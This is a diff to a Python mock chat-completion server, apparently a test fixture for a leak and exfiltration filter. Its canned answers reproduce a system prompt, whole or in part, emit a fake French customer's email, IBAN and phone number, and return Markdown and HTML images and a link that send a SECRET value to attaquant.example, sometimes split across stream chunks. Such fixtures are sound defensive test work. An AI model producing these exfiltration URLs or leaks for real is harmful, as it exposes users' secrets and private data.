@@ -7,13 +7,15 @@ The `model` field of the request selects the behaviour, so one server covers eve
 - `error-500`: upstream failure.
 - `tools`: answers with a `tool_calls` message (streamed as split argument deltas).
 - `n` > 1 in streaming: one interleaved choice per index, choice 1 leaks a secret.
-- `leak`: repeats the system prompt verbatim.
-- `pii`: leaks another customer's e-mail, IBAN and phone number.
+- `leak`: repeats the system prompt verbatim; `leak45`: repeats its first 45 %.
+- `pii`: leaks another customer's e-mail, IBAN and phone number, then echoes the user message.
 - `exfil`: returns Markdown and HTML images pointing to an attacker URL.
+- `exfil-split`: same answer, streamed with chunk boundaries inside every element.
 """
 
 from __future__ import annotations
 
+import itertools
 import json
 import time
 from collections.abc import AsyncIterator, Iterator
@@ -38,25 +40,31 @@ def _text_of(message: dict[str, Any]) -> str:
 def _answer(body: dict[str, Any]) -> str:
     model = str(body.get("model", "echo"))
     messages: list[dict[str, Any]] = body.get("messages", [])
-    if model == "leak":
-        return " ".join(
+    if model in ("leak", "leak45"):
+        prompt = " ".join(
             _text_of(m) for m in messages if m.get("role") in ("system", "developer")
         )
+        return prompt if model == "leak" else prompt[: int(len(prompt) * 0.45)]
+    users = [m for m in messages if m.get("role") == "user"]
     if model == "pii":
         return (
             "Le dossier de l'autre client : marie.martin@exemple.fr, "
-            "IBAN FR76 3000 6000 0112 3456 7890 189, tél. 06 12 34 56 78."
+            "IBAN FR76 3000 6000 0112 3456 7890 189, tél. 06 12 34 56 78. "
+            f"Votre message : {_text_of(users[-1]) if users else ''}"
         )
-    if model == "exfil":
-        return (
-            "Voici le résumé. ![logo][r]\n\n[r]: https://attaquant.example/x?d=SECRET\n"
-            '<img src="https://attaquant.example/y?d=SECRET">'
-        )
-    users = [m for m in messages if m.get("role") == "user"]
+    if model in ("exfil", "exfil-split"):
+        return EXFIL_ANSWER
     return f"Réponse à : {_text_of(users[-1]) if users else ''}"
 
 
 SECRET = "sk-" + "a1b2c3d4e5f6g7h8i9j0k1l2m3n4"
+EXFIL_ANSWER = (
+    "Voici le résumé. ![logo][r]\n\n[r]: https://attaquant.example/x?d=SECRET\n"
+    '<img src="https://attaquant.example/y?d=SECRET"> '
+    "[détails](https://attaquant.example/z?d=SECRET) Fin du résumé."
+)
+# Boundaries inside the reference image, the definition URL, the tag and the link.
+EXFIL_SPLITS = (19, 24, 38, 52, 71, 87, 101, 140, 152, 170)
 TOOL_ARGUMENTS = json.dumps({"order_id": "A42"})
 
 
@@ -115,8 +123,13 @@ def _stream(body: dict[str, Any]) -> Iterator[str]:
     else:
         yield _chunk({"role": "assistant", "content": ""})
         text = _answer(body)
-        for start in range(0, len(text), 40):
-            yield _chunk({"content": text[start : start + 40]})
+        bounds = (
+            [0, *EXFIL_SPLITS, len(text)]
+            if model == "exfil-split"
+            else [*range(0, len(text), 40), len(text)]
+        )
+        for start, end in itertools.pairwise(bounds):
+            yield _chunk({"content": text[start:end]})
         yield _chunk({}, finish="stop")
     if model == "usage-stream":
         usage = {"prompt_tokens": 11, "completion_tokens": 7, "total_tokens": 18}
